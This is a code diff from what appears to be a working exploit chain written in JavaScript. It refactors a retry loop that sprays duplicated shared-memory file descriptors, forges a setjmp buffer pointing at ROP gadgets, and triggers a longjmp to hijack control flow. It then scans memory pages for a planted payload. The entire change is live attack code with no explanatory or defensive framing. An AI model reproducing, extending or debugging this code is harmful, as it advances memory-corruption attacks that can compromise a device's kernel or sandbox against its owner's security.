@@ -2757,7 +2757,12 @@ return;
     const p12fdScans = new Array(P12FD_TOTAL_PAGES);
     const p12fdPayPages = [];
     let p12fdRetryCount = 0;
-    const p12fdScanAll = () => {
+    let p12fdRetryLastL = 0;
+    let p12fdRetryLastH = 0;
+    // All triggerK1 calls must stay inline in boot_native_stage (same JS/C
+    // stack depth as the original setjmp capture); do not wrap them in helpers.
+    for (let p12fdAttempt = 0; p12fdAttempt < 3; p12fdAttempt++) {
+      p12fdRetryCount = p12fdAttempt;
       p12fdPayPages.length = 0;
       p12WaitNs = 50000000;
       for (let pi = 0; pi < P12FD_TOTAL_PAGES; pi++) {
@@ -2767,40 +2772,24 @@ return;
         p12fdScans[pi] = ss;
         if (ss.pays > 0) p12fdPayPages.push(pi);
         if (pi === 0 || pi === 63 || pi === 127 || pi === 191 || pi === 255) {
-          probePre('p12fd-scan-p' + pi + '-pay' + p12fdPayPages.length);
+          probePre('p12fd-scan-a' + p12fdAttempt + '-p' + pi + '-pay' + p12fdPayPages.length);
         }
       }
-    };
-    const p12fdGrowFds = (total) => {
-      let left = total;
-      while (left > 0) {
-        const n = left > 450 ? 450 : left;
-        p12fdBuildDup(n, p12_shm_fd);
+      if (p12fdPayPages.length > 0 || p12fdAttempt === 2) break;
+      let p12fdLeft = p12fdAttempt === 0 ? 2049 : 4097;
+      while (p12fdLeft > 0) {
+        const p12fdChunk = p12fdLeft > 450 ? 450 : p12fdLeft;
+        p12fdBuildDup(p12fdChunk, p12_shm_fd);
         forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
         triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-        left -= n;
+        p12fdLeft -= p12fdChunk;
       }
-    };
-    p12fdScanAll();
-    if (p12fdPayPages.length === 0) {
-      p12fdRetryCount = 1;
-      p12fdGrowFds(2049);
-      const p12fdR1L = stage_view.getUint32(RESULT_OFF, true), p12fdR1H = stage_view.getUint32(RESULT_OFF + 4, true);
+      p12fdRetryLastL = stage_view.getUint32(RESULT_OFF, true);
+      p12fdRetryLastH = stage_view.getUint32(RESULT_OFF + 4, true);
       p12_frame(6, 12, 0, 0, 0, 0, 0);
       seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
       triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-      probePost('p12fd-retry-grow1', `last=0x${hex32(p12fdR1H)}${hex32(p12fdR1L)}`);
-      p12fdScanAll();
-    }
-    if (p12fdPayPages.length === 0) {
-      p12fdRetryCount = 2;
-      p12fdGrowFds(4097);
-      const p12fdR2L = stage_view.getUint32(RESULT_OFF, true), p12fdR2H = stage_view.getUint32(RESULT_OFF + 4, true);
-      p12_frame(6, 12, 0, 0, 0, 0, 0);
-      seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
-      triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-      probePost('p12fd-retry-grow2', `last=0x${hex32(p12fdR2H)}${hex32(p12fdR2L)}`);
-      p12fdScanAll();
+      probePost(p12fdAttempt === 0 ? 'p12fd-retry-grow1' : 'p12fd-retry-grow2', `last=0x${hex32(p12fdRetryLastH)}${hex32(p12fdRetryLastL)}`);
     }
 
     p12WaitNs = 100000000;
